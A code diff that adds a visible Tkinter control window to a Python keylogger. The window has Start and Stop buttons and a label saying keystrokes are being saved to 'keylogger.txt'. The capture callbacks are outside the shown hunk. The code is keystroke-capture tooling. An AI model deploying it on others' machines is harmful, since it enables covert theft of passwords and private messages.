@@ -58,3 +58,47 @@ def on_release(key: _Any) -> None:
 
 
 _LISTENER = _keyboard.Listener(on_press=on_press, on_release=on_release)
+
+
+def start_keylogger():
+    """
+    Initiates the keylogger, enabling keystroke logging.
+    """
+
+    listener = _LISTENER
+    listener.start()
+    label.config(
+        text="[+] Keylogger is running!\n[!] Saving the keys in 'keylogger.txt'"
+    )
+    start_button.config(state="disabled")
+    stop_button.config(state="normal")
+
+
+def stop_keylogger():
+    """
+    Stops the keylogger, halting keystroke logging.
+    """
+
+    listener = _LISTENER
+    listener.stop()
+    label.config(text="Keylogger stopped.")
+    start_button.config(state="normal")
+    stop_button.config(state="disabled")
+
+if __name__ == "__main__":
+    root = _Tk()
+    root.title("Keylogger")
+
+    label = _Label(root, text='Click "Start" to begin key logging...')
+    label.config(anchor=_CENTER)
+    label.pack()
+
+    start_button = _Button(root, text="Start", command=start_keylogger)
+    start_button.pack(side=_LEFT)
+
+    stop_button = _Button(root, text="Stop", command=stop_keylogger, state="disabled")
+    stop_button.pack(side=_RIGHT)
+
+    root.geometry("250x250")
+
+    root.mainloop()
